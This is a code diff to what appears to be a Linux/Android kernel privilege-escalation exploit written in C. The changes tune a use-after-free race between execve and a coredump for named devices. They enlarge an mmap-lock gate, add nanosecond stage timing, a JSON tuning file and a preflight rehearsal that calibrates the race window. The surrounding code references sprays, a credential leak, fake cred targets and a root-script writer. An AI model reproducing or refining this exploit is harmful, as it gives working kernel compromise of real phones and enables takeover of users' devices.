@@ -60,6 +60,7 @@
 #include "handoff_script.h"
 #include "kbuilds.h"
 #include "profile_fields.h"
+#include "profile/json.h"
 #include "support/cpu_pin.h"
 #include "vrko/vrko_tag.h"
 
@@ -265,9 +266,53 @@ static int g_avail[TRACE_CPUS], g_n_avail;
  * not be starved by the main target's spin on locker[0], and the crash must
  * happen while the exec is still in de_thread. */
 static int g_gate_cpu = -1, g_crash_cpu = -1;
-/* The gate holds the mmap write lock with a dedicated fragmented range,
- * larger than the lockers' one, so the hold covers de_thread reliably. */
-static unsigned g_gate_vmas = 8000;
+/* Gate VMA count.  The hold is the fragmented mprotect walk, and its floor
+ * must cover the exec side's queueing; 50,000 matches the QEMU result on the
+ * HONOR Image.  The count shrinks on mmap failure because the tool cannot
+ * read vm.max_map_count (denied to its uid). */
+#define GATE_VMAS_DEFAULT 50000u
+#define GATE_VMAS_FLOOR 4000u
+static unsigned g_gate_vmas = GATE_VMAS_DEFAULT;
+static unsigned g_gate_vmas_used;
+/* In-run measurement: one shared page created by the parent before the plant
+ * fork.  Every field is a plain store or a vDSO clock read; nothing here is a
+ * syscall in the window. */
+struct plant_stage
+{
+    _Atomic unsigned stage, err, timeout;
+    _Atomic unsigned long long t[6]; /* 1 gate-in, 2 crash released,
+                                      3 crasher seen, 4 entering execve,
+                                      5 execve returned */
+    _Atomic unsigned long long t_crash_flag, t_crash_fault;
+    _Atomic unsigned long long gate_hold_us;
+    _Atomic unsigned gate_vmas;
+};
+static struct plant_stage *g_stage_page;
+/* The preflight's calibrated post-handshake margin (ns); 0 keeps the
+ * iteration spin. */
+static unsigned long long g_preflight_margin_ns;
+static unsigned g_preflight_n = 2;
+static unsigned g_preflight_factor = 3;
+static unsigned long long g_preflight_floor_ns = 200000ull;
+static unsigned long long g_preflight_cap_ns = 2000000ull;
+static int g_preflight_on = -1;
+
+static unsigned long long now_ns(void)
+{
+    struct timespec ts;
+
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    return (unsigned long long)ts.tv_sec * 1000000000ull +
+           (unsigned long long)ts.tv_nsec;
+}
+
+static void stage_mark(unsigned n)
+{
+    if (!g_stage_page)
+        return;
+    atomic_store(&g_stage_page->t[n], now_ns());
+    atomic_store(&g_stage_page->stage, n);
+}
 /* CPU-only preemption margin after the crasher's g_crashing flag: covers the
  * crasher being preempted between the store and its fault.  The event itself
  * is the flag, not a duration. */
@@ -1357,30 +1402,62 @@ static int prepare_fragmented_range(void)
     return 0;
 }
 
-/* The gate's own fragmented range: mapped PROT_READ, mprotected PROT_NONE at
- * the rendezvous.  A change of protection, so the walk is not a no-op. */
-static int prepare_gate_range(void)
+/* One gate count: mapped PROT_READ, mprotected PROT_NONE at the rendezvous.
+ * A change of protection, so the walk is not a no-op. */
+static int try_gate_range(unsigned pages)
 {
-    size_t len = (size_t)g_gate_vmas * PAGE;
+    size_t len = (size_t)pages * PAGE;
     int fd = (int)syscall(SYS_memfd_create, "gate-page", 1);
     void *base;
 
-    if (fd < 0 || ftruncate(fd, PAGE))
+    if (fd < 0)
         return -1;
+    if (ftruncate(fd, PAGE))
+    {
+        close(fd);
+        return -1;
+    }
     base = mmap(NULL, len, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
     if (base == MAP_FAILED)
+    {
+        close(fd);
         return -1;
-    for (unsigned long i = 0; i < g_gate_vmas; i++)
+    }
+    for (unsigned long i = 0; i < pages; i++)
     {
         void *want = (char *)base + i * PAGE;
 
         if (mmap(want, PAGE, PROT_READ, MAP_SHARED | MAP_FIXED, fd, 0) != want)
+        {
+            close(fd);
+            munmap(base, len);
             return -1;
+        }
     }
     close(fd);
     g_gate_base = base;
     g_gate_len = len;
+    g_gate_vmas_used = pages;
     return 0;
+}
+
+/* The gate's own fragmented range.  The tool cannot read vm.max_map_count, so
+ * a count the device refuses degrades instead of failing the plant. */
+static int prepare_gate_range(void)
+{
+    unsigned n = g_gate_vmas;
+
+    for (;;)
+    {
+        if (!try_gate_range(n))
+            return 0;
+        if (n <= GATE_VMAS_FLOOR)
+            break;
+        n /= 2;
+        if (n < GATE_VMAS_FLOOR)
+            n = GATE_VMAS_FLOOR;
+    }
+    return -1;
 }
 
 static int locker_fn(void *x)
@@ -1424,6 +1501,11 @@ static int gate_fn(void *x)
          * an in-window line for a diagnostic run only (it is a syscall in the
          * remaining window and costs the landing, like TIMER_CRASH_LOG). */
         atomic_store(&g_gate_hold_us, (int)us);
+        if (g_stage_page)
+        {
+            atomic_store(&g_stage_page->gate_hold_us, (unsigned long long)us);
+            atomic_store(&g_stage_page->gate_vmas, g_gate_vmas_used);
+        }
         if (getenv("TIMER_GATE_DIAG"))
             logf("[+] gate diag: rc=%ld errno=%d hold=%ldus\n", rc, errno,
                  us);
@@ -1502,7 +1584,11 @@ static int crasher_fn(void *x)
     /* Userspace handshake (no syscall): the exec waits for this before its
      * execve, so the crasher's coredump is already on its way to the write
      * lock when the exec's read request is made. */
+    if (g_stage_page)
+        atomic_store(&g_stage_page->t_crash_flag, now_ns());
     atomic_store(&g_crashing, 1);
+    if (g_stage_page)
+        atomic_store(&g_stage_page->t_crash_fault, now_ns());
     *(volatile int *)0 = 1;
     return 0;
 }
@@ -1584,6 +1670,7 @@ static void *exec_thread(void *x)
         atomic_store(&g_gate_go, 1);
         while (!atomic_load(&g_gate_in))
             sched_yield();
+        stage_mark(1);
         for (volatile unsigned long i = 0; i < 50000UL; i++)
             __asm__ volatile("" ::: "memory");
     }
@@ -1597,6 +1684,7 @@ static void *exec_thread(void *x)
          * crasher's state (that poll was open/read/close + logf in the
          * window and is gone). */
         atomic_store(&g_crash_now, 1);
+        stage_mark(2);
         if (g_gate_env)
         {
             /* Event-ordered head start: wait for the crasher to publish that
@@ -1608,8 +1696,30 @@ static void *exec_thread(void *x)
 
             while (!atomic_load(&g_crashing) && i < g_crash_wait)
                 i++;
-            for (i = 0; i < g_gate_spin; i++)
-                __asm__ volatile("" ::: "memory");
+            {
+                unsigned long long t3 = now_ns();
+
+                if (g_stage_page)
+                {
+                    atomic_store(&g_stage_page->timeout,
+                                 (!atomic_load(&g_crashing) &&
+                                  i >= g_crash_wait) ? 1u : 0u);
+                    atomic_store(&g_stage_page->t[3], t3);
+                    atomic_store(&g_stage_page->stage, 3);
+                }
+                if (g_preflight_margin_ns)
+                {
+                    unsigned long long until = t3 + g_preflight_margin_ns;
+
+                    while (now_ns() < until)
+                        ;
+                }
+                else
+                {
+                    for (i = 0; i < g_gate_spin; i++)
+                        __asm__ volatile("" ::: "memory");
+                }
+            }
         }
     }
     if (g_arm_w >= 0)
@@ -1620,7 +1730,13 @@ static void *exec_thread(void *x)
         close(g_arm_w);
         g_arm_w = -1;
     }
+    stage_mark(4);
     execve("/proc/self/exe", argv, envp);
+    if (g_stage_page)
+    {
+        atomic_store(&g_stage_page->err, (unsigned)errno);
+        stage_mark(5);
+    }
     _exit(123);
 }
 
@@ -2249,6 +2365,440 @@ static void *spray_thread(void *x)
     return NULL;
 }
 
+/* Internal tuning: not the profile schema and not user-facing.  The compiled
+ * defaults below are overridden by an optional private JSON document
+ * (--tuning) and finally by the diagnostic TIMER_* environment. */
+struct timer_tuning
+{
+    int gate; /* -1 auto (trigger), 0/1 explicit */
+    unsigned gate_vmas;
+    unsigned gate_spin;
+    unsigned crash_wait;
+    unsigned stage_attempts;
+    unsigned long vma_count;
+    int spray_pre;
+    int spray_post;
+    int spray_early;
+    int log_on_victim;
+    int spray_idle;  /* -1 auto */
+    int leader_away; /* -1 auto */
+    int kill_dump;   /* -1 auto */
+    int preflight;   /* -1 auto, 0/1 explicit */
+    unsigned preflight_n;
+    unsigned preflight_factor;
+    unsigned long long preflight_floor_ns;
+    unsigned long long preflight_cap_ns;
+};
+static struct timer_tuning g_tuning =
+{
+    .gate = -1,
+    .gate_vmas = GATE_VMAS_DEFAULT,
+    .gate_spin = 50000,
+    .crash_wait = 50000000,
+    .stage_attempts = 8,
+    .vma_count = VMA_COUNT_DEFAULT,
+    .spray_pre = SPRAY_PRE,
+    .spray_post = SPRAY_POST,
+    .spray_early = 0,
+    .log_on_victim = 0,
+    .spray_idle = -1,
+    .leader_away = -1,
+    .kill_dump = -1,
+    .preflight = -1,
+    .preflight_n = 2,
+    .preflight_factor = 3,
+    .preflight_floor_ns = 200000ull,
+    .preflight_cap_ns = 2000000ull,
+};
+
+static int tune_u64(const struct gl_json_value *obj, const char *key,
+                    unsigned long long *out)
+{
+    const struct gl_json_value *v = obj ? gl_json_get(obj, key) : NULL;
+
+    if (!v || v->type == GL_JSON_NULL)
+        return -1;
+    return gl_json_u64(v, out);
+}
+
+static int tune_bool(const struct gl_json_value *obj, const char *key, int *out)
+{
+    const struct gl_json_value *v = obj ? gl_json_get(obj, key) : NULL;
+
+    if (!v || v->type != GL_JSON_BOOL)
+        return -1;
+    return gl_json_bool(v, out);
+}
+
+static void tuning_apply(void)
+{
+    if (g_tuning.gate >= 0)
+        g_gate_env = (g_tuning.gate != 0) && (TRIGGER == TRIGGER_CORE_STATE);
+    g_gate_vmas = g_tuning.gate_vmas;
+    g_gate_spin = g_tuning.gate_spin;
+    g_crash_wait = g_tuning.crash_wait;
+    g_stage_attempts = (int)g_tuning.stage_attempts;
+    g_vma_count = g_tuning.vma_count;
+    g_spray_pre = g_tuning.spray_pre;
+    g_spray_post = g_tuning.spray_post;
+    g_spray_early = g_tuning.spray_early;
+    g_log_on_victim = g_tuning.log_on_victim;
+    if (g_tuning.spray_idle >= 0)
+        g_spray_idle = g_tuning.spray_idle;
+    if (g_tuning.leader_away >= 0)
+        g_leader_away = g_tuning.leader_away;
+    if (g_tuning.kill_dump >= 0)
+        g_kill_dump = g_tuning.kill_dump;
+    if (g_tuning.preflight >= 0)
+        g_preflight_on = g_tuning.preflight;
+    g_preflight_n = g_tuning.preflight_n;
+    g_preflight_factor = g_tuning.preflight_factor;
+    g_preflight_floor_ns = g_tuning.preflight_floor_ns;
+    g_preflight_cap_ns = g_tuning.preflight_cap_ns;
+}
+
+static int tuning_load(const char *path)
+{
+    FILE *f;
+    char *buf;
+    size_t len = 0;
+    struct gl_json_document doc;
+    char err[256];
+    const struct gl_json_value *root, *o;
+    unsigned long long v;
+    int b;
+
+    if (!path || !*path)
+        return 0;
+    f = fopen(path, "rb");
+    if (!f)
+    {
+        logf("[-] tuning: cannot open %s (using defaults)\n", path);
+        return -1;
+    }
+    buf = malloc(64u << 10);
+    if (!buf)
+    {
+        fclose(f);
+        return -1;
+    }
+    while (len < (64u << 10))
+    {
+        size_t n = fread(buf + len, 1, (64u << 10) - len, f);
+
+        if (!n)
+            break;
+        len += n;
+    }
+    fclose(f);
+    if (gl_json_parse(buf, len, &doc, err, sizeof(err)))
+    {
+        logf("[-] tuning: %s (using defaults)\n", err);
+        free(buf);
+        return -1;
+    }
+    root = &doc.root;
+    if ((o = gl_json_get(root, "gate")) && o->type == GL_JSON_OBJECT)
+    {
+        if (!tune_bool(o, "enabled", &b))
+            g_tuning.gate = b;
+        if (!tune_u64(o, "vmas", &v) && v >= 256 && v <= 60000)
+            g_tuning.gate_vmas = (unsigned)v;
+        if (!tune_u64(o, "spin", &v) && v <= 100000000ull)
+            g_tuning.gate_spin = (unsigned)v;
+        if (!tune_u64(o, "crash_wait", &v))
+            g_tuning.crash_wait = (unsigned)v;
+    }
+    if ((o = gl_json_get(root, "preflight")) && o->type == GL_JSON_OBJECT)
+    {
+        if (!tune_bool(o, "on", &b))
+            g_tuning.preflight = b;
+        if (!tune_u64(o, "n", &v) && v >= 1 && v <= 4)
+            g_tuning.preflight_n = (unsigned)v;
+        if (!tune_u64(o, "factor", &v) && v >= 1 && v <= 10)
+            g_tuning.preflight_factor = (unsigned)v;
+        if (!tune_u64(o, "floor_us", &v) && v <= 1000000ull)
+            g_tuning.preflight_floor_ns = v * 1000ull;
+        if (!tune_u64(o, "cap_us", &v) && v <= 10000000ull)
+            g_tuning.preflight_cap_ns = v * 1000ull;
+        if (g_tuning.preflight_floor_ns > g_tuning.preflight_cap_ns)
+            g_tuning.preflight_floor_ns = g_tuning.preflight_cap_ns;
+    }
+    if ((o = gl_json_get(root, "spray")) && o->type == GL_JSON_OBJECT)
+    {
+        if (!tune_u64(o, "pre", &v) && v <= 1000000ull)
+            g_tuning.spray_pre = (int)v;
+        if (!tune_u64(o, "post", &v) && v <= 1000000ull)
+            g_tuning.spray_post = (int)v;
+        if (!tune_bool(o, "early", &b))
+            g_tuning.spray_early = b;
+        if (!tune_bool(o, "idle", &b))
+            g_tuning.spray_idle = b;
+        if (!tune_bool(o, "log_on_victim", &b))
+            g_tuning.log_on_victim = b;
+    }
+    if (!tune_u64(root, "stage_attempts", &v) && v >= 1 && v <= 64)
+        g_tuning.stage_attempts = (unsigned)v;
+    if (!tune_u64(root, "vma_count", &v) && v >= 256 && v <= 60000)
+        g_tuning.vma_count = (unsigned long)v;
+    if (!tune_bool(root, "leader_away", &b))
+        g_tuning.leader_away = b;
+    if (!tune_bool(root, "kill_dump", &b))
+        g_tuning.kill_dump = b;
+    gl_json_free(&doc);
+    free(buf);
+    logf("[+] tuning %s: gate=%d vmas=%u spin=%u crash_wait=%u attempts=%u "
+         "vma_count=%lu preflight=%d n=%u factor=%u floor=%lluus cap=%lluus\n",
+         path, g_tuning.gate, g_tuning.gate_vmas, g_tuning.gate_spin,
+         g_tuning.crash_wait, g_tuning.stage_attempts, g_tuning.vma_count,
+         g_tuning.preflight, g_tuning.preflight_n, g_tuning.preflight_factor,
+         g_tuning.preflight_floor_ns / 1000, g_tuning.preflight_cap_ns / 1000);
+    return 0;
+}
+
+static void plant_env_init(void)
+{
+    const char *e;
+
+    /* Compiled trigger defaults, then the internal tuning document (loaded
+     * once at startup by tuning_load), then the diagnostic environment. */
+    g_gate_env = (TRIGGER == TRIGGER_CORE_STATE);
+    g_spray_idle = (TRIGGER == TRIGGER_CORE_STATE);
+    g_leader_away = (TRIGGER == TRIGGER_CORE_STATE);
+    g_kill_dump = (TRIGGER == TRIGGER_CORE_STATE);
+    tuning_apply();
+
+    /* TAXONOMY BUILD: 0/0 forces the B-free state (page frees, no spray can
+     * take it), which is what the reap-cost test needs. */
+    if ((e = getenv("TIMER_SPRAY_PRE")))
+        g_spray_pre = atoi(e);
+    if ((e = getenv("TIMER_SPRAY_POST")))
+        g_spray_post = atoi(e);
+    if ((e = getenv("TIMER_SPRAY_EARLY")))
+        g_spray_early = atoi(e);
+    if ((e = getenv("TIMER_LOG_ON_VICTIM")))
+        g_log_on_victim = atoi(e);
+    /* The mmap-lock gate is the default for the core_state trigger; the env
+     * is only an opt-out (TIMER_GATE=0, A/B and diagnostics).  It has no
+     * effect on the killable trigger, whose choreography never spawns the
+     * gate. */
+    if ((e = getenv("TIMER_GATE")))
+        g_gate_env = (TRIGGER == TRIGGER_CORE_STATE) && atoi(e) != 0;
+    if ((e = getenv("TIMER_GATE_SPIN")))
+        g_gate_spin = strtoul(e, NULL, 10);
+    if ((e = getenv("TIMER_GATE_WAIT")))
+        g_crash_wait = strtoul(e, NULL, 10);
+    if ((e = getenv("TIMER_GATE_VMAS")))
+    {
+        unsigned long v = strtoul(e, NULL, 10);
+
+        if (v >= 256 && v <= 60000)
+            g_gate_vmas = (unsigned)v;
+    }
+    if ((e = getenv("TIMER_SPRAY_IDLE")))
+        g_spray_idle = atoi(e);
+    if ((e = getenv("TIMER_LEADER_AWAY")))
+        g_leader_away = atoi(e);
+    if ((e = getenv("TIMER_KILL_DUMP")))
+        g_kill_dump = atoi(e);
+    if ((e = getenv("TIMER_STAGE_ATTEMPTS")))
+        g_stage_attempts = atoi(e);
+    if ((e = getenv("TIMER_VMA_COUNT")))
+    {
+        unsigned long v = strtoul(e, NULL, 10);
+
+        if (v >= 256 && v <= 60000)
+            g_vma_count = v;
+    }
+    if ((e = getenv("TIMER_PREFLIGHT")))
+        g_preflight_on = atoi(e) != 0;
+    if ((e = getenv("TIMER_PREFLIGHT_N")))
+        g_preflight_n = (unsigned)atoi(e);
+    if ((e = getenv("TIMER_PREFLIGHT_FACTOR")))
+        g_preflight_factor = (unsigned)atoi(e);
+    if ((e = getenv("TIMER_PREFLIGHT_FLOOR_US")))
+        g_preflight_floor_ns = strtoull(e, NULL, 10) * 1000ull;
+    if ((e = getenv("TIMER_PREFLIGHT_CAP_US")))
+        g_preflight_cap_ns = strtoull(e, NULL, 10) * 1000ull;
+    if (g_stage_attempts < 1)
+        g_stage_attempts = 1;
+    if (g_preflight_n < 1)
+        g_preflight_n = 1;
+    if (g_preflight_n > 4)
+        g_preflight_n = 4;
+    if (g_preflight_factor < 1)
+        g_preflight_factor = 1;
+    if (g_preflight_floor_ns > g_preflight_cap_ns)
+        g_preflight_floor_ns = g_preflight_cap_ns;
+}
+
+/* Log the stage page relative to the gate-in stamp (absolute us when no gate
+ * ran).  The relative unit is microseconds. */
+static void log_plant_stage(int tag, const char *when)
+{
+    unsigned long long t1, t2, t3, t4, t5, cf, cx;
+    long long r2, r3, r4, r5, rcf, rcx;
+
+    if (!g_stage_page)
+        return;
+    t1 = atomic_load(&g_stage_page->t[1]);
+    t2 = atomic_load(&g_stage_page->t[2]);
+    t3 = atomic_load(&g_stage_page->t[3]);
+    t4 = atomic_load(&g_stage_page->t[4]);
+    t5 = atomic_load(&g_stage_page->t[5]);
+    cf = atomic_load(&g_stage_page->t_crash_flag);
+    cx = atomic_load(&g_stage_page->t_crash_fault);
+    if (t1)
+    {
+        r2 = (long long)(t2 - t1) / 1000;
+        r3 = (long long)(t3 - t1) / 1000;
+        r4 = (long long)(t4 - t1) / 1000;
+        r5 = (long long)(t5 - t1) / 1000;
+        rcf = (long long)(cf - t1) / 1000;
+        rcx = (long long)(cx - t1) / 1000;
+        if (!t2) r2 = -1;
+        if (!t3) r3 = -1;
+        if (!t4) r4 = -1;
+        if (!t5) r5 = -1;
+        if (!cf) rcf = -1;
+        if (!cx) rcx = -1;
+    }
+    else
+    {
+        r2 = t2 ? (long long)(t2 / 1000) : -1;
+        r3 = t3 ? (long long)(t3 / 1000) : -1;
+        r4 = t4 ? (long long)(t4 / 1000) : -1;
+        r5 = t5 ? (long long)(t5 / 1000) : -1;
+        rcf = cf ? (long long)(cf / 1000) : -1;
+        rcx = cx ? (long long)(cx / 1000) : -1;
+    }
+    logf("[stage] plant%d %s stage=%u err=%u timeout=%u hold=%lluus vmas=%u "
+         "margin=%lluns t1=%lld t2=%lld t3=%lld t4=%lld t5=%lld "
+         "cf=%lld cx=%lld us(%s)\n",
+         tag, when, atomic_load(&g_stage_page->stage),
+         atomic_load(&g_stage_page->err), atomic_load(&g_stage_page->timeout),
+         atomic_load(&g_stage_page->gate_hold_us),
+         atomic_load(&g_stage_page->gate_vmas), g_preflight_margin_ns,
+         (long long)(t1 ? 0 : -1), r2, r3, r4, r5, rcf, rcx,
+         t1 ? "rel" : "abs");
+}
+
+/* One payload-free rehearsal of the target choreography.  Returns the
+ * crasher's store->fault gap in ns, or 0 when no stamp was produced. */
+static unsigned long long preflight_once(void)
+{
+    int ready_p[2], ack_p[2], tid_p[2], timer_go[2];
+    pid_t T;
+    char ch;
+    struct plant_ids ids = {0, 0, 0};
+    int st = 0, reaped = 0;
+    unsigned long long gap = 0;
+
+    if (pipe(ready_p) || pipe(ack_p) || pipe(tid_p) || pipe(timer_go))
+        return 0;
+    if (!g_stage_page)
+    {
+        void *sp = mmap(NULL, PAGE, PROT_READ | PROT_WRITE,
+                        MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+
+        if (sp != MAP_FAILED)
+            g_stage_page = sp;
+    }
+    if (g_stage_page)
+        memset(g_stage_page, 0, PAGE);
+    T = fork();
+    if (T == 0)
+    {
+        close(ready_p[0]);
+        close(ack_p[1]);
+        close(tid_p[0]);
+        close(timer_go[1]);
+        setpgid(0, 0);
+        g_ready_w = ready_p[1];
+        g_ack_r = ack_p[0];
+        g_tid_w = tid_p[1];
+        g_timer_go_r = timer_go[0];
+        g_arm_w = -1;
+        run_target();
+        _exit(115);
+    }
+    if (T < 0)
+        return 0;
+    close(ready_p[1]);
+    close(ack_p[0]);
+    close(tid_p[1]);
+    close(timer_go[0]);
+    g_timer_go_w = timer_go[1];
+    if (read(ready_p[0], &ch, 1) == 1)
+    {
+        ssize_t rd;
+
+        (void)!write(ack_p[1], "A", 1);
+        rd = read(tid_p[0], &ids, sizeof(ids));
+        (void)rd;
+        (void)!write(g_timer_go_w, "x", 1);
+    }
+    close(g_timer_go_w);
+    g_timer_go_w = -1;
+    for (int i = 0; i < 5000 && !reaped; i++)
+    {
+        pid_t r = waitpid(T, &st, WNOHANG);
+
+        if (r == T)
+            reaped = 1;
+        else
+            usleep(1000);
+    }
+    kill(-T, SIGKILL);
+    if (!reaped)
+        waitpid(T, &st, 0);
+    if (g_stage_page)
+    {
+        unsigned long long tf = atomic_load(&g_stage_page->t_crash_fault);
+        unsigned long long tc = atomic_load(&g_stage_page->t_crash_flag);
+
+        if (tf > tc)
+            gap = tf - tc;
+    }
+    logf("[preflight] target=%d reaped=%d gap=%lluns hold=%lluus vmas=%u\n",
+         T, reaped, gap, atomic_load(&g_stage_page->gate_hold_us),
+         atomic_load(&g_stage_page->gate_vmas));
+    return gap;
+}
+
+static void preflight_run(void)
+{
+    unsigned long long gap_max = 0, margin;
+
+    plant_env_init();
+    if (g_preflight_on == 0)
+        return;
+    if (TRIGGER != TRIGGER_CORE_STATE)
+        return;
+    if (!g_gate_env)
+        return;
+    for (unsigned i = 0; i < g_preflight_n; i++)
+    {
+        unsigned long long g = preflight_once();
+
+        if (g > gap_max)
+            gap_max = g;
+    }
+    if (!gap_max)
+    {
+        logf("[-] preflight: no gap measured; keeping the iteration margin\n");
+        return;
+    }
+    margin = gap_max * g_preflight_factor;
+    if (margin < g_preflight_floor_ns)
+        margin = g_preflight_floor_ns;
+    if (margin > g_preflight_cap_ns)
+        margin = g_preflight_cap_ns;
+    g_preflight_margin_ns = margin;
+    logf("[+] preflight: gap=%lluns x%u margin=%lluns\n", gap_max,
+         g_preflight_factor, margin);
+}
+
 static void run_plant(unsigned long long target, int tag, int mode,
                       struct plant_res *res, unsigned char *raw)
 {
@@ -2261,57 +2811,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     long t_arm = -1, t_go = 0;
     memset(res, 0, sizeof(*res));
     memset(&g_tax, 0, sizeof(g_tax)); /* V3B: per-attempt classification */
-    {
-        /* TAXONOMY BUILD: 0/0 forces the B-free state (page frees, no spray
-         * can take it), which is what the reap-cost test needs. */
-        const char *e = getenv("TIMER_SPRAY_PRE");
-
-        if (e)
-            g_spray_pre = atoi(e);
-        if ((e = getenv("TIMER_SPRAY_POST")))
-            g_spray_post = atoi(e);
-        if ((e = getenv("TIMER_SPRAY_EARLY")))
-            g_spray_early = atoi(e);
-        if ((e = getenv("TIMER_LOG_ON_VICTIM")))
-            g_log_on_victim = atoi(e);
-        /* The mmap-lock gate is the default for the core_state trigger; the
-         * env is only an opt-out (TIMER_GATE=0, A/B and diagnostics).  It has
-         * no effect on the killable trigger, whose choreography never spawns
-         * the gate. */
-        g_gate_env = (TRIGGER == TRIGGER_CORE_STATE);
-        if ((e = getenv("TIMER_GATE")))
-            g_gate_env = (TRIGGER == TRIGGER_CORE_STATE) && atoi(e) != 0;
-        if ((e = getenv("TIMER_GATE_SPIN")))
-            g_gate_spin = strtoul(e, NULL, 10);
-        if ((e = getenv("TIMER_GATE_WAIT")))
-            g_crash_wait = strtoul(e, NULL, 10);
-        /* The 5.10 (core_state) scheduling default, 2026-11-21: quiet victim
-         * + no dump.  The killable path keeps its own (sched_yield) schedule
-         * so the 6.1/6.6 behaviour is unchanged.  Env overrides both ways. */
-        if ((e = getenv("TIMER_SPRAY_IDLE")))
-            g_spray_idle = atoi(e);
-        else if (TRIGGER == TRIGGER_CORE_STATE)
-            g_spray_idle = 1;
-        if ((e = getenv("TIMER_LEADER_AWAY")))
-            g_leader_away = atoi(e);
-        else if (TRIGGER == TRIGGER_CORE_STATE)
-            g_leader_away = 1;
-        if ((e = getenv("TIMER_KILL_DUMP")))
-            g_kill_dump = atoi(e);
-        else if (TRIGGER == TRIGGER_CORE_STATE)
-            g_kill_dump = 1;
-        if ((e = getenv("TIMER_STAGE_ATTEMPTS")))
-            g_stage_attempts = atoi(e);
-        if ((e = getenv("TIMER_VMA_COUNT")))
-        {
-            unsigned long v = strtoul(e, NULL, 10);
-
-            if (v >= 256 && v <= 60000)
-                g_vma_count = v;
-        }
-        if (g_stage_attempts < 1)
-            g_stage_attempts = 1;
-    }
+    plant_env_init();
     logf("[+] vma range: %lu VMAs (%lu MB)\n", g_vma_count,
          (g_vma_count * PAGE) >> 20);
     logf("[+] spray schedule: %s (pre=%d post=%d) main_on_victim=%d gate=%d idle=%d leader_away=%d kill_dump=%d\n",
@@ -2324,6 +2824,16 @@ static void run_plant(unsigned long long target, int tag, int mode,
         logf("[-] plant%d pipe failed\n", tag);
         return;
     }
+    if (!g_stage_page)
+    {
+        void *sp = mmap(NULL, PAGE, PROT_READ | PROT_WRITE,
+                        MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+
+        if (sp != MAP_FAILED)
+            g_stage_page = sp;
+    }
+    if (g_stage_page)
+        memset(g_stage_page, 0, PAGE);
     pid_t T = fork();
     if (T < 0)
     {
@@ -2699,6 +3209,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     }
     logf("[+] plant%d target=%d etid=%d zombie code=%d status=%d\n",
          tag, T, etid, si.si_code, si.si_status);
+    log_plant_stage(tag, "zombie");
     if (t_arm >= 0)
         logf("[+] plant%d arm->zombie %ld ms\n", tag, now_ms() - t_arm);
     if (g_dump_kill_seen >= 0)
@@ -2874,6 +3385,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     if (getenv("TIMER_TRACE_KEEP"))
         wr(TR "/tracing_on", "0"); /* freeze the reap's probe records */
     logf("[+] plant%d reaped status=%#x\n", tag, st);
+    log_plant_stage(tag, "reap");
     res->A = V + g_timer_node_off;
     res->ok = 1;
     logf("[+] plant%d write mode=%s target=%#llx\n", tag,
@@ -3460,6 +3972,7 @@ int main(int argc, char **argv)
     int have_profile = 0;
     int argi = 1;
     const char *profile_path = NULL;
+    const char *tuning_path = NULL;
     const char *vr_tag_clear = NULL;
     const char *mode;
 
@@ -3479,6 +3992,18 @@ int main(int argc, char **argv)
         if (!strncmp(argv[argi], "--profile=", 10))
         {
             profile_path = argv[argi] + 10;
+            argi++;
+            continue;
+        }
+        if (!strcmp(argv[argi], "--tuning") && argi + 1 < argc)
+        {
+            tuning_path = argv[argi + 1];
+            argi += 2;
+            continue;
+        }
+        if (!strncmp(argv[argi], "--tuning=", 9))
+        {
+            tuning_path = argv[argi] + 9;
             argi++;
             continue;
         }
@@ -3580,6 +4105,8 @@ int main(int argc, char **argv)
         return 0;
     }
     logf("[+] build %s\n", release);
+    if (tuning_path)
+        tuning_load(tuning_path);
 
     if (!strcmp(mode, "wait"))
         return wait_child_main(argi + 1 < argc ? argv[argi + 1] : "verify",
@@ -3666,6 +4193,10 @@ int main(int argc, char **argv)
         write_ksu_script();
     ensure_pool();
     ensure_raw();
+    /* The preflight runs after the base calibration and the credential leak,
+     * immediately before the first plant: running it earlier disturbed the
+     * calibration's page-event capture on the diting 5.10. */
+    preflight_run();
 
     unsigned long long fake_cred_a = 0; /* the verified-repair target */
 
